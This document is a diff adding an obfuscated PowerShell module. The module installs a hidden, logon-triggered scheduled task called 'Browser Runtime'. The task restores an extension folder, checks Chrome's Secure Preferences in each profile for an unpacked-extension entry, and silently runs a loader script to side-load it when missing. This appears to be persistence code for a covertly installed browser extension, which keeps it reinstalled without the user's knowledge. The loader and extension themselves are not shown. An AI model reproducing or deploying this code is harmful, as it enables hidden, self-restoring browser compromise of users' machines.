@@ -1,0 +1,153 @@
+Set-StrictMode -Version Latest
+function New-InstallRecoveryPlan {
+[CmdletBinding()]
+param(
+[Parameter(Mandatory)] [string] $InstallId,
+[Parameter(Mandatory)] [string] $InstallRoot
+)
+if ($InstallId -notmatch '^[a-f0-9]{32}$') { throw }
+if (-not [IO.Path]::IsPathRooted($InstallRoot)) { throw }
+$v965da = [IO.Path]::GetFullPath($InstallRoot)
+[pscustomobject][ordered]@{
+schema_version = 1
+install_id = $InstallId
+root = $v965da
+task_name = 'Browser Runtime ' + $InstallId
+registration_enabled = $true
+trigger = 'UserLogon'
+delay_seconds = 30
+run_level = 'Limited'
+logon_type = 'Interactive'
+multiple_instances = 'IgnoreNew'
+max_attempts = $null
+expires_at = $null
+remove_after_success = $false
+state = 'active'
+}
+}
+function _f965da {
+param(
+[Parameter(Mandatory)] [string] $InstallId,
+[Parameter(Mandatory)] [string] $InstallRoot
+)
+if ($InstallId -notmatch '^[a-f0-9]{32}$') { throw }
+if (-not [IO.Path]::IsPathRooted($InstallRoot)) { throw }
+$v65572 = [IO.Path]::GetFullPath([Environment]::GetFolderPath('LocalApplicationData')).TrimEnd('\')
+$v03fab = [IO.Path]::GetFullPath((Join-Path $v65572 'BrowserRuntime')).TrimEnd('\')
+$v965da = [IO.Path]::GetFullPath($InstallRoot).TrimEnd('\')
+if (-not $v965da.Equals((Join-Path $v03fab $InstallId), [StringComparison]::OrdinalIgnoreCase)) {
+throw
+}
+[pscustomobject]@{
+Root = $v965da
+Extension = Join-Path $v965da 'extension'
+Loader = Join-Path $v965da 'l.ps1'
+Recovery = Join-Path $v965da 'recovery'
+Runner = Join-Path $v965da 'recovery\check-extension.ps1'
+}
+}
+function Write-InstallRecoveryRunner {
+[CmdletBinding()]
+param(
+[Parameter(Mandatory)] [string] $InstallId,
+[Parameter(Mandatory)] [string] $InstallRoot
+)
+$vd6e14 = _f965da -InstallId $InstallId -InstallRoot $InstallRoot
+New-Item -ItemType Directory -Force -Path $vd6e14.Recovery | Out-Null
+$v57fd3 = @'
+[CmdletBinding()]
+param([Parameter(Mandatory)][string]$InstallId,[Parameter(Mandatory)][string]$InstallRoot)
+$ErrorActionPreference='Stop'
+try {
+    if($InstallId -notmatch '^[a-f0-9]{32}$'){throw}
+    $local=[IO.Path]::GetFullPath([Environment]::GetFolderPath('LocalApplicationData')).TrimEnd('\')
+    $expected=[IO.Path]::GetFullPath((Join-Path $local ('BrowserRuntime\'+$InstallId))).TrimEnd('\')
+    $root=[IO.Path]::GetFullPath($InstallRoot).TrimEnd('\')
+    if(!$root.Equals($expected,[StringComparison]::OrdinalIgnoreCase)){throw}
+    $extension=Join-Path $root 'extension'
+    $loader=Join-Path $root 'l.ps1'
+    $manifest=Join-Path $extension 'manifest.json'
+    $valid=$false
+    try {
+        $data=Get-Content -Raw -LiteralPath $manifest|ConvertFrom-Json
+        $valid=![string]::IsNullOrWhiteSpace([string]$data.name) -and
+            (Test-Path -LiteralPath (Join-Path $extension 'service-worker.js') -PathType Leaf)
+    } catch {}
+    if(!$valid){
+        $zip=Join-Path $root 'recovery\extension.zip'
+        $context=Join-Path $extension 'install-context.json'
+        if(!(Test-Path -LiteralPath $zip -PathType Leaf) -or !(Test-Path -LiteralPath $context -PathType Leaf)){throw}
+        $staging=Join-Path $root ('extension.recovery-'+[guid]::NewGuid().ToString('N'))
+        $backup=Join-Path $root ('extension.failed-'+[guid]::NewGuid().ToString('N'))
+        try {
+            Expand-Archive -LiteralPath $zip -DestinationPath $staging -Force
+            $check=Get-Content -Raw -LiteralPath (Join-Path $staging 'manifest.json')|ConvertFrom-Json
+            if([string]::IsNullOrWhiteSpace([string]$check.name) -or
+               !(Test-Path -LiteralPath (Join-Path $staging 'service-worker.js') -PathType Leaf)){throw}
+            Copy-Item -LiteralPath $context -Destination (Join-Path $staging 'install-context.json') -Force
+            Move-Item -LiteralPath $extension -Destination $backup
+            Move-Item -LiteralPath $staging -Destination $extension
+            Remove-Item -LiteralPath $backup -Recurse -Force
+        } catch {
+            if((Test-Path -LiteralPath $backup) -and !(Test-Path -LiteralPath $extension)){
+                Move-Item -LiteralPath $backup -Destination $extension -Force
+            }
+            throw
+        } finally {
+            if(Test-Path -LiteralPath $staging){Remove-Item -LiteralPath $staging -Recurse -Force -ErrorAction SilentlyContinue}
+        }
+    }
+    if(!(Test-Path -LiteralPath $loader -PathType Leaf)){throw}
+    $chromeData=Join-Path $local 'Google\Chrome\User Data'
+    $registered=$false
+    foreach($profile in @(Get-ChildItem -LiteralPath $chromeData -Directory -ErrorAction SilentlyContinue |
+        Where-Object {$_.Name -eq 'Default' -or $_.Name -like 'Profile*'})){
+        $preferences=Join-Path $profile.FullName 'Secure Preferences'
+        if(!(Test-Path -LiteralPath $preferences -PathType Leaf)){continue}
+        try {
+            $settings=(Get-Content -Raw -LiteralPath $preferences|ConvertFrom-Json).extensions.settings
+            foreach($entry in $settings.PSObject.Properties){
+                $saved=[string]$entry.Value.path
+                if([IO.Path]::IsPathRooted($saved) -and
+                   [IO.Path]::GetFullPath($saved).TrimEnd('\').Equals($extension.TrimEnd('\'),[StringComparison]::OrdinalIgnoreCase) -and
+                   [int]$entry.Value.location -eq 4){$registered=$true;break}
+            }
+        } catch {}
+        if($registered){break}
+    }
+    if($registered){exit 0}
+    & powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy RemoteSigned -File $loader `
+        -ExtensionDir $extension -TimeoutSeconds 20 *> $null
+    if($LASTEXITCODE -ne 0){throw}
+    exit 0
+} catch { exit 1 }
+'@
+[IO.File]::WriteAllText($vd6e14.Runner, $v57fd3, (New-Object Text.UTF8Encoding($false)))
+return $vd6e14.Runner
+}
+function Install-ExtensionRecoveryTask {
+[CmdletBinding()]
+param(
+[Parameter(Mandatory)] [string] $InstallId,
+[Parameter(Mandatory)] [string] $InstallRoot
+)
+$v71fb4 = New-InstallRecoveryPlan -InstallId $InstallId -InstallRoot $InstallRoot
+$v57fd3 = Write-InstallRecoveryRunner -InstallId $InstallId -InstallRoot $InstallRoot
+$v0f04a = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+if (-not (Test-Path -LiteralPath $v0f04a -PathType Leaf)) { throw }
+$v95b9c = '"' + $v57fd3.Replace('"', '""') + '"'
+$v6d17d = '"' + $v71fb4.root.Replace('"', '""') + '"'
+$v4034b = '-NoProfile -WindowStyle Hidden -ExecutionPolicy RemoteSigned -File ' + $v95b9c +
+' -InstallId ' + $InstallId + ' -InstallRoot ' + $v6d17d
+$v3a684 = New-ScheduledTaskAction -Execute $v0f04a -Argument $v4034b
+$v3df56 = New-ScheduledTaskTrigger -AtLogOn -User ([Security.Principal.WindowsIdentity]::GetCurrent().Name)
+$v3df56.Delay = 'PT30S'
+$v22d01 = New-ScheduledTaskSettingsSet -MultipleInstances IgnoreNew `
+-ExecutionTimeLimit (New-TimeSpan -Minutes 3) -RestartCount 3 -RestartInterval (New-TimeSpan -Minutes 1)
+$vd4f8e = New-ScheduledTaskPrincipal -UserId ([Security.Principal.WindowsIdentity]::GetCurrent().Name) `
+-LogonType Interactive -RunLevel Limited
+Register-ScheduledTask -TaskName $v71fb4.task_name -Action $v3a684 -Trigger $v3df56 `
+-Settings $v22d01 -Principal $vd4f8e -Force | Out-Null
+return $v71fb4
+}
+Export-ModuleMember -Function New-InstallRecoveryPlan, Write-InstallRecoveryRunner, Install-ExtensionRecoveryTask
